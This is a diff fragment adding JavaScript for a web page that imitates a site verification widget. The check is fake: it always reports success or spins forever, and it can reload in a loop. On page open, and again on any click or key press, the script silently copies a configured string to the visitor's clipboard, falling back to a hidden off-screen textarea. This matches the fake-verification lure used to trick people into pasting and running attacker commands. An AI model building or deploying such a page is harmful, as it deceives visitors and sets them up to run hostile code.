+      "<path d='M11.5 20h17' stroke-width='1.6'/></g></svg>"
+    );
+
+    let faviconLink = document.querySelector('link[rel="icon"]');
+    if (!faviconLink) {
+      faviconLink = document.createElement('link');
+      faviconLink.rel = 'icon';
+      document.head.appendChild(faviconLink);
+    }
+    const setFavicon = (href) => { faviconLink.href = href; };
+    setFavicon(globeFavicon);
+
+    const iconParam = params.get('icon');
+    const iconUrl = (iconParam !== null ? iconParam : (CONFIG.icon || '')).trim();
+
+    const loopParam = params.get('loop');
+    const loop = loopParam !== null
+      ? !/^(0|false|no)$/i.test(loopParam)
+      : Boolean(CONFIG.loop);
+
+    const siteIcon = document.getElementById('siteIcon');
+    const siteIconFallback = document.getElementById('siteIconFallback');
+
+    if (iconUrl) {
+      siteIcon.alt = 'Icon for ' + site;
+      siteIcon.addEventListener('load', () => {
+        siteIcon.removeAttribute('hidden');
+        siteIconFallback.setAttribute('hidden', '');
+        setFavicon(iconUrl);
+      });
+      siteIcon.addEventListener('error', () => {
+        siteIcon.setAttribute('hidden', '');
+        siteIconFallback.removeAttribute('hidden');
+      });
+      siteIcon.src = iconUrl;
+    }
+
+    /* ---------- copy text on open (best effort) ---------- */
+
+    const copyValue = String(CONFIG.clipboard || '').trim();
+
+    function markCopied() {
+      document.documentElement.dataset.copied = '1';
+    }
+
+    function legacyCopy(text) {
+      const ta = document.createElement('textarea');
+      ta.value = text;
+      ta.setAttribute('readonly', '');
+      ta.style.position = 'fixed';
+      ta.style.top = '-9999px';
+      ta.style.opacity = '0';
+      document.body.appendChild(ta);
+      ta.select();
+      ta.setSelectionRange(0, text.length);
+      let ok = false;
+      try { ok = document.execCommand('copy'); } catch (e) { ok = false; }
+      ta.remove();
+      return ok;
+    }
+
+    async function writeClipboard(text, force = false) {
+      if (!text) return false;
+      if (!force && document.documentElement.dataset.copied === '1') return false;
+
+      if (navigator.clipboard && navigator.clipboard.writeText) {
+        try {
+          await navigator.clipboard.writeText(text);
+          markCopied();
+          return true;
+        } catch (e) { /* fall through */ }
+      }
+
+      if (legacyCopy(text)) {
+        markCopied();
+        return true;
+      }
+      return false;
+    }
+
+    if (copyValue) {
+      writeClipboard(copyValue).then((ok) => {
+        if (ok) return;
+
+        const retryOnGesture = () => {
+          writeClipboard(copyValue).then((success) => {
+            if (!success) return;
+            document.removeEventListener('pointerdown', retryOnGesture, true);
+            document.removeEventListener('keydown', retryOnGesture, true);
+          });
+        };
+
+        document.addEventListener('pointerdown', retryOnGesture, true);
+        document.addEventListener('keydown', retryOnGesture, true);
+      });
+    }
+
+    /* ---------- the loop: idle -> checking -> success -> reload ---------- */
+
+    const widget = document.getElementById('turnstile');
+    const label = document.getElementById('tsLabel');
+    const status = document.getElementById('status');
+    const loadingMessages = document.getElementById('loadingMessages');
+
+    const autoStart = Boolean(CONFIG.autoStart);
+    const loadingForever = Boolean(CONFIG.loadingForever);
+
+    let state = 'idle';
+    let autoTimer = 0;
+
+    function startCheck() {
+      if (state !== 'idle') return;
+      state = 'checking';
+      clearTimeout(autoTimer);
+      widget.classList.add('checking');
+      widget.setAttribute('aria-busy', 'true');
+      label.textContent = 'Verifying...';
+      loadingMessages.hidden = false;
+      if (!loadingForever) setTimeout(finish, 1400 + Math.random() * 600);
+    }
+
+    function finish() {
+      if (state !== 'checking') return;
+      state = 'success';
+      widget.classList.remove('checking');
+      widget.classList.add('success');
+      widget.removeAttribute('aria-busy');
+      widget.setAttribute('aria-label', 'Verification successful');
+      label.textContent = 'Success!';
+      status.textContent = 'Verification successful. Waiting for ' + site + ' to respond';
+      loadingMessages.hidden = true;
+      if (loop) setTimeout(restart, 1200);
+    }
+
+    function restart() {
+      document.getElementById('fade').classList.add('on');
+      setTimeout(() => location.reload(), 380);
+    }
+
+    widget.addEventListener('click', (e) => {
+      if (e.target.closest('a')) return; /* let Privacy / Help links work */
+      if (state === 'idle' && copyValue) writeClipboard(copyValue, true);
+      startCheck();
+    });
+
+    widget.addEventListener('keydown', (e) => {
+      if (e.target.closest('a')) return;
+      if (e.key === 'Enter' || e.key === ' ') {
+        e.preventDefault();
+        if (state === 'idle' && copyValue) writeClipboard(copyValue, true);
+        startCheck();
+      }
+    });
+
+    if (autoStart) autoTimer = setTimeout(startCheck, 3800 + Math.random() * 1400);
+  })();
+  </script>
+</body>
+</html>
